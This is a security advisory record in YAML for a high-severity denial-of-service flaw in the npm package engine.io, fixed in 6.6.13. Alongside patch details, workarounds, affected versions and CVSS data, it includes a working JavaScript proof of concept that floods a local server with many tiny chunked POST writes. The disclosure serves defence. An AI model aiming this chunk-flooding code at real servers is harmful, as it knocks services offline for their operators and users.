@@ -1,0 +1,257 @@
+advisory_id: GHSA-c8pq-854x-25q2
+datasource_id: github_osv/GHSA-c8pq-854x-25q2
+datasource_url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/12/GHSA-c8pq-854x-25q2/GHSA-c8pq-854x-25q2.json
+aliases:
+  - CVE-2026-144306
+summary: "Socket.IO: Engine.IO DoS via memory exhaustion\n### Summary\n\nA Denial-of-Service\
+  \ (DoS) vulnerability exists in Engine.IO server due to **unbounded chunk buffering** when\
+  \ processing polling POST requests.\n\n**This vulnerability primarily affects direct connections\
+  \ to the Engine.IO server** (without a reverse proxy), as most reverse proxies (Nginx, HAProxy,\
+  \ Apache) will concatenate chunks before forwarding them to the backend. An attacker with\
+  \ direct access could send a request body split into many small chunks, forcing the server\
+  \ to create excessive string objects and causing memory exhaustion.\n\n### Proof of concept\n\
+  \n```js\nimport http from \"node:http\";\nimport { Server } from \"engine.io\";\nimport {\
+  \ Socket } from \"engine.io-client\";\n\n// Start a vulnerable Engine.IO server\nconst engine\
+  \ = new Server();\nconst server = http.createServer();\nengine.attach(server);\n\nserver.listen(3000,\
+  \ async () => {\n  console.log(\"Vulnerable server listening on port 3000\");\n\n  // Create\
+  \ a connection first to get a session ID\n  const client = new Socket(\"ws://localhost:3000\"\
+  , { transports: [\"polling\"] });\n  await new Promise((resolve) => client.on(\"open\", resolve));\n\
+  \n  // Attacker: Send polling POST with many small chunks (exceeds safe buffer limit)\n  const\
+  \ nodeReq = http.request(\n    {\n      hostname: \"localhost\",\n      port: 3000,\n    \
+  \  path: `/engine.io/?transport=polling&EIO=4&sid=${client.id}`,\n      method: \"POST\",\n\
+  \      headers: {\n        \"Content-Type\": \"text/plain\",\n        \"Transfer-Encoding\"\
+  : \"chunked\",\n      },\n    },\n    (res) => {\n      console.log(\"Response status:\",\
+  \ res.statusCode);\n      client.close();\n      server.close();\n    }\n  );\n\n  // Send\
+  \ many small chunks to exhaust memory\n  for (let i = 0; i < 50_000; i++) {\n    nodeReq.write(\"\
+  a\");\n  }\n  nodeReq.end();\n});\n```\n\n**Expected Result:** The server may run out of memory\
+  \ or experience severe performance degradation due to excessive string concatenation and chunk\
+  \ buffering.\n\n### Patches\n\nFixed in:\n\n- `engine.io@6.6.13` (via commit https://github.com/socketio/socket.io/commit/f0df289212e6ff138723933e33db891796f4d3d1)\n\
+  \n### Workarounds\n\nIn vulnerable versions, the issue can be mitigated by:\n\n1. **Using\
+  \ a reverse proxy** (e.g., Nginx, HAProxy, Apache) - Most reverse proxies concatenate chunks\
+  \ before forwarding, effectively neutralizing this attack vector\n2. **Limiting request body\
+  \ size at the reverse proxy level** (e.g., Nginx `client_max_body_size`)\n3. **Rate limiting\
+  \ connections per IP** to prevent chunk flooding\n4. **Disabling polling transport** if your\
+  \ application only needs WebSocket:\n \n```js\nconst engine = new Server({\n  transports:\
+  \ [\"websocket\"]\n});\n```\n\nNote: These are **temporary mitigations**. Upgrading to `engine.io@6.6.13`\
+  \ and above is the recommended fix.\n\n### Credits\n\nThe vulnerability was responsibly disclosed\
+  \ by [Salih Çağlar İspirli](https://github.com/hicay)."
+impacted_packages:
+  - purl: pkg:npm/engine.io
+    affected_versions: vers:npm/<6.6.13
+    fixed_versions: vers:npm/6.6.13
+    affected_packages:
+      - pkg:npm/engine.io@0.1.0
+      - pkg:npm/engine.io@0.1.1
+      - pkg:npm/engine.io@0.1.2
+      - pkg:npm/engine.io@0.2.0
+      - pkg:npm/engine.io@0.2.1
+      - pkg:npm/engine.io@0.2.2
+      - pkg:npm/engine.io@0.3.0
+      - pkg:npm/engine.io@0.3.1
+      - pkg:npm/engine.io@0.3.2
+      - pkg:npm/engine.io@0.3.3
+      - pkg:npm/engine.io@0.3.4
+      - pkg:npm/engine.io@0.3.5
+      - pkg:npm/engine.io@0.3.7
+      - pkg:npm/engine.io@0.3.8
+      - pkg:npm/engine.io@0.3.9
+      - pkg:npm/engine.io@0.3.10
+      - pkg:npm/engine.io@0.4.1
+      - pkg:npm/engine.io@0.4.2
+      - pkg:npm/engine.io@0.4.3
+      - pkg:npm/engine.io@0.5.0
+      - pkg:npm/engine.io@0.6.0
+      - pkg:npm/engine.io@0.6.1
+      - pkg:npm/engine.io@0.6.2
+      - pkg:npm/engine.io@0.6.3
+      - pkg:npm/engine.io@0.7.0
+      - pkg:npm/engine.io@0.7.1
+      - pkg:npm/engine.io@0.7.2
+      - pkg:npm/engine.io@0.7.3
+      - pkg:npm/engine.io@0.7.4
+      - pkg:npm/engine.io@0.7.5
+      - pkg:npm/engine.io@0.7.6
+      - pkg:npm/engine.io@0.7.7
+      - pkg:npm/engine.io@0.7.8
+      - pkg:npm/engine.io@0.7.9
+      - pkg:npm/engine.io@0.7.10
+      - pkg:npm/engine.io@0.7.11
+      - pkg:npm/engine.io@0.7.12
+      - pkg:npm/engine.io@0.7.13
+      - pkg:npm/engine.io@0.7.14
+      - pkg:npm/engine.io@0.8.0
+      - pkg:npm/engine.io@0.8.1
+      - pkg:npm/engine.io@0.8.2
+      - pkg:npm/engine.io@0.9.0
+      - pkg:npm/engine.io@1.0.0
+      - pkg:npm/engine.io@1.0.1
+      - pkg:npm/engine.io@1.0.2
+      - pkg:npm/engine.io@1.0.3
+      - pkg:npm/engine.io@1.0.4
+      - pkg:npm/engine.io@1.0.5
+      - pkg:npm/engine.io@1.1.0
+      - pkg:npm/engine.io@1.1.1
+      - pkg:npm/engine.io@1.2.0
+      - pkg:npm/engine.io@1.2.1
+      - pkg:npm/engine.io@1.2.2
+      - pkg:npm/engine.io@1.3.0
+      - pkg:npm/engine.io@1.3.1
+      - pkg:npm/engine.io@1.4.0
+      - pkg:npm/engine.io@1.4.1
+      - pkg:npm/engine.io@1.4.2
+      - pkg:npm/engine.io@1.4.3
+      - pkg:npm/engine.io@1.5.0
+      - pkg:npm/engine.io@1.5.1
+      - pkg:npm/engine.io@1.5.2
+      - pkg:npm/engine.io@1.5.3
+      - pkg:npm/engine.io@1.5.4
+      - pkg:npm/engine.io@1.6.0
+      - pkg:npm/engine.io@1.6.1
+      - pkg:npm/engine.io@1.6.2
+      - pkg:npm/engine.io@1.6.3
+      - pkg:npm/engine.io@1.6.4
+      - pkg:npm/engine.io@1.6.5
+      - pkg:npm/engine.io@1.6.6
+      - pkg:npm/engine.io@1.6.7
+      - pkg:npm/engine.io@1.6.8
+      - pkg:npm/engine.io@1.6.9
+      - pkg:npm/engine.io@1.6.10
+      - pkg:npm/engine.io@1.6.11
+      - pkg:npm/engine.io@1.7.0
+      - pkg:npm/engine.io@1.7.1
+      - pkg:npm/engine.io@1.7.2
+      - pkg:npm/engine.io@1.8.0
+      - pkg:npm/engine.io@1.8.1
+      - pkg:npm/engine.io@1.8.2
+      - pkg:npm/engine.io@1.8.3
+      - pkg:npm/engine.io@1.8.4
+      - pkg:npm/engine.io@1.8.5
+      - pkg:npm/engine.io@2.0.0
+      - pkg:npm/engine.io@2.0.1
+      - pkg:npm/engine.io@2.0.2
+      - pkg:npm/engine.io@2.1.0
+      - pkg:npm/engine.io@2.1.1
+      - pkg:npm/engine.io@3.0.0
+      - pkg:npm/engine.io@3.1.0
+      - pkg:npm/engine.io@3.1.1
+      - pkg:npm/engine.io@3.1.2
+      - pkg:npm/engine.io@3.1.3
+      - pkg:npm/engine.io@3.1.4
+      - pkg:npm/engine.io@3.1.5
+      - pkg:npm/engine.io@3.2.0
+      - pkg:npm/engine.io@3.2.1
+      - pkg:npm/engine.io@3.3.0
+      - pkg:npm/engine.io@3.3.1
+      - pkg:npm/engine.io@3.3.2
+      - pkg:npm/engine.io@3.4.0
+      - pkg:npm/engine.io@3.4.1
+      - pkg:npm/engine.io@3.4.2
+      - pkg:npm/engine.io@3.5.0
+      - pkg:npm/engine.io@3.6.0
+      - pkg:npm/engine.io@3.6.1
+      - pkg:npm/engine.io@3.6.2
+      - pkg:npm/engine.io@3.6.3
+      - pkg:npm/engine.io@4.0.0-alpha.0
+      - pkg:npm/engine.io@4.0.0-alpha.1
+      - pkg:npm/engine.io@4.0.0
+      - pkg:npm/engine.io@4.0.1
+      - pkg:npm/engine.io@4.0.2
+      - pkg:npm/engine.io@4.0.3
+      - pkg:npm/engine.io@4.0.4
+      - pkg:npm/engine.io@4.0.5
+      - pkg:npm/engine.io@4.0.6
+      - pkg:npm/engine.io@4.1.0
+      - pkg:npm/engine.io@4.1.1
+      - pkg:npm/engine.io@4.1.2
+      - pkg:npm/engine.io@5.0.0
+      - pkg:npm/engine.io@5.1.0
+      - pkg:npm/engine.io@5.1.1
+      - pkg:npm/engine.io@5.2.0
+      - pkg:npm/engine.io@5.2.1
+      - pkg:npm/engine.io@6.0.0
+      - pkg:npm/engine.io@6.0.1
+      - pkg:npm/engine.io@6.1.0
+      - pkg:npm/engine.io@6.1.1
+      - pkg:npm/engine.io@6.1.2
+      - pkg:npm/engine.io@6.1.3
+      - pkg:npm/engine.io@6.2.0-alpha.1
+      - pkg:npm/engine.io@6.2.0
+      - pkg:npm/engine.io@6.2.1
+      - pkg:npm/engine.io@6.3.0
+      - pkg:npm/engine.io@6.3.1
+      - pkg:npm/engine.io@6.4.0
+      - pkg:npm/engine.io@6.4.1
+      - pkg:npm/engine.io@6.4.2
+      - pkg:npm/engine.io@6.5.0-alpha.1
+      - pkg:npm/engine.io@6.5.0
+      - pkg:npm/engine.io@6.5.1
+      - pkg:npm/engine.io@6.5.2-alpha.1
+      - pkg:npm/engine.io@6.5.2
+      - pkg:npm/engine.io@6.5.3
+      - pkg:npm/engine.io@6.5.4
+      - pkg:npm/engine.io@6.5.5
+      - pkg:npm/engine.io@6.6.0
+      - pkg:npm/engine.io@6.6.1
+      - pkg:npm/engine.io@6.6.2
+      - pkg:npm/engine.io@6.6.3
+      - pkg:npm/engine.io@6.6.4
+      - pkg:npm/engine.io@6.6.5
+      - pkg:npm/engine.io@6.6.6
+      - pkg:npm/engine.io@6.6.7
+      - pkg:npm/engine.io@6.6.8
+      - pkg:npm/engine.io@6.6.9
+      - pkg:npm/engine.io@6.6.10
+      - pkg:npm/engine.io@6.6.11
+      - pkg:npm/engine.io@6.6.12
+    fixed_packages:
+      - pkg:npm/engine.io@6.6.13
+    fixed_in_commits: []
+    introduced_in_commits: []
+  - purl: pkg:github/socketio/socket.io
+    affected_versions:
+    fixed_versions:
+    affected_packages: []
+    fixed_packages: []
+    fixed_in_commits:
+      - vcs_url: https://github.com/socketio/socket.io
+        commit: f0df289212e6ff138723933e33db891796f4d3d1
+        patch_text:
+    introduced_in_commits: []
+severities:
+  - score: '7.5'
+    scoring_system: cvssv3.1
+    scoring_elements: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/12/GHSA-c8pq-854x-25q2/GHSA-c8pq-854x-25q2.json
+  - score: HIGH
+    scoring_system: generic_textual
+    scoring_elements:
+    published_at:
+    url:
+weaknesses:
+  - CWE-770
+references:
+  - url: https://github.com/socketio/socket.io
+    reference_type:
+    reference_id:
+  - url: https://github.com/socketio/socket.io/commit/f0df289212e6ff138723933e33db891796f4d3d1
+    reference_type:
+    reference_id:
+  - url: https://github.com/socketio/socket.io/releases/tag/engine.io@6.6.13
+    reference_type:
+    reference_id:
+  - url: https://github.com/socketio/socket.io/security/advisories/GHSA-c8pq-854x-25q2
+    reference_type:
+    reference_id:
+  - url: https://nvd.nist.gov/vuln/detail/CVE-2026-144306
+    reference_type:
+    reference_id: CVE-2026-144306
+exploits: []
+status: Published
+date_published: '2026-12-04 21:53:24+00:00'
+computed_metrics:
+  precedence: 200
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '6.8'
+  risk_score: '3.4'
